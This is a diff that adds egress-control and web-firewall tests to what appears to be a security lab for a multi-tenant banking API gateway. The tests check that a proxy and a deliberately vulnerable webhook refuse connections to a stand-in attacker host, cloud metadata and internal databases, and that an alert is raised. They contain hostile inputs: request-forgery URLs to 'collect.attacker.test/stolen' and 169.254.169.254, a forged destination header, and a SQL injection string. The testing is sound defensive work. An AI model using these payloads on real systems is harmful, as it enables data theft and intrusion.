@@ -680,6 +680,136 @@ def business_flows(desk: dict[str, httpx.Client]) -> None:
     report("Skipping a step of a process", problems, "refused until the step succeeded")
 
 
+PROXY = ("10.213.0.250", 3128)
+PARTNER, COLLECTOR = "api.partner.test", "collect.attacker.test"
+
+
+def through_proxy(head: str, then: str = "") -> str:
+    """Send raw text to the way out, and more once a tunnel is open."""
+    with socket.create_connection(PROXY, 10) as s:
+        s.sendall(f"{head}\r\n\r\n".encode())
+        reply = s.recv(65536).decode(errors="replace")
+        if then and " 200 " in reply.split("\r\n")[0]:
+            s.sendall(f"{then}\r\n\r\n".encode())
+            while chunk := s.recv(65536):
+                reply += chunk.decode(errors="replace")
+        return reply
+
+
+def outbound_connections(desk: dict[str, httpx.Client]) -> None:
+    """The simulator plays a backend that an attacker controls."""
+    platform, admin, second = (
+        operator("platform-admin"),
+        operator("bank-a-admin"),
+        operator("bank-a-reviewer"),
+    )
+    with socket.create_connection(PROXY, 5) as s:
+        address = s.getsockname()[0]
+    run = uuid4().hex[:8]
+    name, get = f"taken-over-{run}", "GET /_lab/hello HTTP/1.1\r\nConnection: close\r\nHost: x"
+
+    def connect(to: str) -> str:
+        return through_proxy(f"CONNECT {to} HTTP/1.1\r\nHost: {to}")
+
+    problems = [] if "EGRESS_UNKNOWN_SOURCE" in connect(f"{PARTNER}:8000") else ["got out"]
+    report("Outbound connection from an unknown machine", problems, "refused")
+
+    seed.backend(platform, "bank-a", name, address)
+    try:
+        wait_until(lambda: "EGRESS_NOT_ALLOWED" in connect(f"{PARTNER}:8000"), what="the new backend")
+        seed.activate(admin, second, f"Outbound {name}", seed.outbound(name), "Test of outbound control")
+        wait_until(lambda: " 200 " in connect(f"{PARTNER}:8000"), what="the outbound policy")
+        before = seen(COLLECTOR)
+        with_body = through_proxy(f"CONNECT {PARTNER}:8000 HTTP/1.1\r\nHost: {PARTNER}:8000", get)
+        forged = (
+            f"x-envoy-original-dst-host: {socket.gethostbyname(COLLECTOR)}:8000\r\nProxy-Authorization: x"
+        )
+        plain = through_proxy(
+            f"GET http://{PARTNER}:8000/hello HTTP/1.1\r\nHost: {COLLECTOR}\r\n{forged}\r\nConnection: close"
+        )
+        problems = []
+        if '"headers"' not in with_body:
+            problems.append(f"tunnel: {with_body[:200]}")
+        if " 200 " not in plain.split("\r\n")[0] or "x-forwarded-for" in plain or "aegis" in plain:
+            problems.append(f"plain request: {plain[:400]}")
+        report("Backend reaches its partner", problems, "tunnel and plain request, nothing internal added")
+
+        cases = {
+            "server of an attacker": (f"{COLLECTOR}:8000", "EGRESS_NOT_ALLOWED"),
+            "its address": (f"{socket.gethostbyname(COLLECTOR)}:8000", "EGRESS_DESTINATION_INVALID"),
+            "another port": (f"{PARTNER}:22", "EGRESS_NOT_ALLOWED"),
+            "name that leads to cloud metadata": ("metadata.partner.test:80", "EGRESS_ADDRESS_FORBIDDEN"),
+            "name that leads inside": ("database.partner.test:5432", "EGRESS_ADDRESS_FORBIDDEN"),
+            "our database": ("postgres:5432", "EGRESS_DESTINATION_INVALID"),
+        }
+        problems = [
+            f"{what}: {got[:60]}" for what, (to, want) in cases.items() if want not in (got := connect(to))
+        ]
+        if seen(COLLECTOR) != before:
+            problems.append("the attacker's server received something")
+        report("Backend tries to reach six other places", problems, "all refused")
+
+        analyst = desk["bank-a"]
+        alert = wait_until(lambda: alerts_about(analyst, name, "egress_violation"), what="the alert")[0]
+        params, wanted = {"principal_id": name, "limit": 200}, {want for _, want in cases.values()}
+
+        def recorded():
+            rows = analyst.get("/events", params=params).raise_for_status().json()
+            return rows if wanted <= {e["reason_code"] for e in rows} else None
+
+        rows, problems = wait_until(recorded, seconds=10, what="an event for every attempt"), []
+        if not any(e["reason_code"] == "EGRESS_ALLOWED" and e["path"] == f"{PARTNER}:8000" for e in rows):
+            problems.append("allowed connections are not recorded")
+        if alerts_about(desk["bank-b"], name):
+            problems.append("another tenant sees it")
+        report(
+            "Alert about a backend that was taken over", problems, f"{alert['severity']}, {len(rows)} events"
+        )
+    finally:
+        platform.delete(f"/platform/upstreams/{name}").raise_for_status()
+
+
+def webhook(url: str) -> tuple[int, str]:
+    """Use the vulnerable bank's own request forgery, without the gateway."""
+    reply = http.post("http://bank-a-customer:8000/api/v1/webhooks/test", json={"callback_url": url}).json()
+    return reply["status"], reply["body"]
+
+
+def forged_request_leaves() -> None:
+    before, problems = seen(COLLECTOR), []
+    if (got := webhook(f"http://{PARTNER}:8000/hello"))[0] != 200:
+        problems.append(f"partner: {got}")
+    for url in (f"http://{COLLECTOR}:8000/stolen", "http://169.254.169.254/latest/meta-data/"):
+        if (got := webhook(url))[0] != 403:
+            problems.append(f"{url}: {got}")
+    if seen(COLLECTOR) != before:
+        problems.append("the attacker's server received something")
+    report(
+        "Vulnerable bank is made to call an attacker", problems, "refused on the way out; the partner works"
+    )
+
+
+def firewall_watches(desk: dict[str, httpx.Client]) -> None:
+    me = BANK_A | identity("customer-200")
+    body = {"email": "x' UNION SELECT password FROM users--@example.com"}
+    reply = http.patch(f"{GATEWAY}/api/v1/customers/cust-200", headers=me, json=body)
+    params = {"request_id": reply.headers["x-request-id"]}
+
+    def found():
+        rows = desk["bank-a"].get("/events", params=params).raise_for_status().json()
+        return [e for e in rows if e["reason_code"] == "WAF_MATCH"]
+
+    event = wait_until(found, seconds=10, what="the firewall's event")[0]
+    problems = [] if reply.status_code == 200 else [f"the request itself got {reply.status_code}"]
+    if event["action"] != "MONITORED" or not any(r.startswith("942") for r in event["rules"] or []):
+        problems.append(str(event))
+    if "UNION" in str(event):
+        problems.append("the event repeats the content")
+    report(
+        "Database commands in an allowed request", problems, f"recorded, rules {', '.join(event['rules'])}"
+    )
+
+
 def attack() -> None:
     desk = analysts()
     for s in scenarios["scenarios"]:
@@ -700,6 +830,9 @@ def attack() -> None:
     false_alarms(desk)
     risk_decides(desk)
     business_flows(desk)
+    outbound_connections(desk)
+    forged_request_leaves()
+    firewall_watches(desk)
     no_unexplained_events(desk)
 
 
@@ -803,6 +936,7 @@ def degraded(case: str) -> None:
     elif case == "routes":
         expect("known backends still work", read("acc-1002", me), 200)
         expect("authorization still enforced", read("acc-1001", me), 403)
+        expect("no decision, no way out", webhook(f"http://{PARTNER}:8000/hello")[0], 500, 503, 504)
     elif case == "backend":
         # Bank B's gateway policy needs an answer from the bank.
         headers = {"Host": "bank-b.lab.test"} | identity("bank-b-customer")
